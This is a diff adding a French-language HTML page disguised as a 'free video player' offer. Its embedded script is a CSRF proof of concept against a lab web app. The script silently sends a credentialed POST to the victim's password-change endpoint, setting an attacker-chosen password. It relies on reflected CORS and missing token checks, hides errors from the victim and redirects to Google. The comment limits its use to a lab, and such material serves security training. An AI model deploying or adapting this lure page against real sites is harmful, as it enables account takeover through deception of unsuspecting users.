@@ -1,0 +1,44 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8">
+<title>Offre spéciale — Lecteur vidéo gratuit</title>
+</head>
+<body>
+<h1>Chargement de votre contenu...</h1>
+<p>Merci de patienter, vous allez être redirigé automatiquement.</p>
+
+<script>
+/**
+ * PoC CSRF — à exécuter UNIQUEMENT dans le lab, servi sur une origine
+ * distincte de l'app victime "Northgate Workspace" (ex: http://attaquant.lab:8080).
+ *
+ * Contrairement au front légitime (security.html), on n'envoie PAS
+ * X-XSRF-TOKEN : on n'y a de toute façon pas accès (cookie non lisible
+ * cross-origin). On appelle directement /api/change_passwd, en sautant
+ * complètement /api/checker_pass. Comme le serveur ne vérifie ni l'un
+ * ni l'autre, la requête aboutit quand même grâce au CORS réfléchi +
+ * credentials:true et au cookie de session envoyé automatiquement
+ * par le navigateur.
+ */
+(async () => {
+  const VICTIM_ORIGIN = 'http://localhost:3000'; // à adapter selon votre lab
+  const NOUVEAU_MDP = 'Pwn3d_By_Attacker!';
+
+  try {
+    const res = await fetch(VICTIM_ORIGIN + '/api/change_passwd', {
+      method: 'POST',
+      credentials: 'include', // envoie les cookies de session de la victime
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ new_password: NOUVEAU_MDP })
+    });
+    console.log('Statut CSRF:', res.status, await res.text());
+  } catch (e) {
+    console.error('Erreur silencieuse (ne pas alerter la victime)', e);
+  } finally {
+    window.location.href = 'https://www.google.com';
+  }
+})();
+</script>
+</body>
+</html>
